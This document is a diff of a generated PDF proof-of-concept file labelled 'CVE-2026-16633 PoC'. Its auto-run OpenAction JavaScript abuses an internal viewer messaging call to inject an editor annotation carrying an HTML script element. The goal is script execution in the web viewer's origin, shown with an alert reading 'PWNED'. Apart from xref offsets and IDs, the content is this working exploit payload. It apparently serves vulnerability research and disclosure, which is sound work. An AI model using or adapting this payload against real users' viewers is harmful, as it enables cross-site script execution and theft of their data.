@@ -16,7 +16,7 @@ endobj
 << /Names [(Open) 16 0 R] >>
 endobj
 16 0 obj
-<< /S /JavaScript /JS (try{var P="alert\('PWNED origin='+location.origin\)";var raw=console.valueOf\(\);raw._send\({id:"pdfjs_internal_editor_9001",annotationType:15,pageIndex:9,isClone:true,popupRef:true,rotation:0,thickness:2,opacity:1,color:[255,0,0],rect:[90,620,320,680],paths:{lines:null,points:[[100,630,260,660]]},comment:"c",richText:{str:"c",html:{name:"div",attributes:{class:["f"]},children:[{name:"script",attributes:{},value:P}]}}}\);app.activeDocs[0].pageNum=9;raw._send\({command:"zoom",value:1.15}\);raw._send\({command:"zoom",value:1.2}\);raw._send\({command:"page-num",value:9}\);}catch\(e\){}) >>
+<< /S /JavaScript /JS (try{var P="alert\('PWNED auto origin='+location.origin\)";var raw=console.valueOf\(\);raw._send\({id:"pdfjs_internal_editor_9001",annotationType:15,pageIndex:9,isClone:true,popupRef:true,rotation:0,thickness:2,opacity:1,color:[255,0,0],rect:[90,620,320,680],paths:{lines:null,points:[[100,630,260,660]]},comment:"c",richText:{str:"c",html:{name:"div",attributes:{class:["f"]},children:[{name:"script",attributes:{},value:P}]}}}\);app.activeDocs[0].pageNum=9;raw._send\({command:"zoom",value:1.15}\);raw._send\({command:"zoom",value:1.2}\);raw._send\({command:"page-num",value:9}\);}catch\(e\){}) >>
 endobj
 17 0 obj
 << /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>
@@ -40,7 +40,7 @@ endobj
 << /Type /Annot /Subtype /Widget /Rect [72 700 300 720] /FT /Tx /T (bridge) /V () /F 4 >>
 endobj
 40 0 obj
-<< /Title (CVE-2026-16633 PoC 1796907158587340) /Producer (gen_poc.py) >>
+<< /Title (CVE-2026-16633 PoC 1796907805669175) /Producer (gen_poc.py) >>
 endobj
 xref
 0 41
@@ -61,12 +61,12 @@ xref
 0000000324 00000 n 
 0000000388 00000 n 
 0000000433 00000 n 
-0000001066 00000 n 
-0000001138 00000 n 
-0000001210 00000 n 
-0000001282 00000 n 
-0000001354 00000 n 
-0000001426 00000 n 
+0000001071 00000 n 
+0000001143 00000 n 
+0000001215 00000 n 
+0000001287 00000 n 
+0000001359 00000 n 
+0000001431 00000 n 
 0000000000 65535 f 
 0000000000 65535 f 
 0000000000 65535 f 
@@ -74,7 +74,7 @@ xref
 0000000000 65535 f 
 0000000000 65535 f 
 0000000000 65535 f 
-0000001498 00000 n 
+0000001503 00000 n 
 0000000000 65535 f 
 0000000000 65535 f 
 0000000000 65535 f 
@@ -84,9 +84,9 @@ xref
 0000000000 65535 f 
 0000000000 65535 f 
 0000000000 65535 f 
-0000001604 00000 n 
+0000001609 00000 n 
 trailer
-<< /Size 41 /Root 1 0 R /Info 40 0 R /ID [<D1796907158587340FF> <D1796907158587340FE>] >>
+<< /Size 41 /Root 1 0 R /Info 40 0 R /ID [<D1796907805669175FF> <D1796907805669175FE>] >>
 startxref
-1694
+1699
 %%EOF
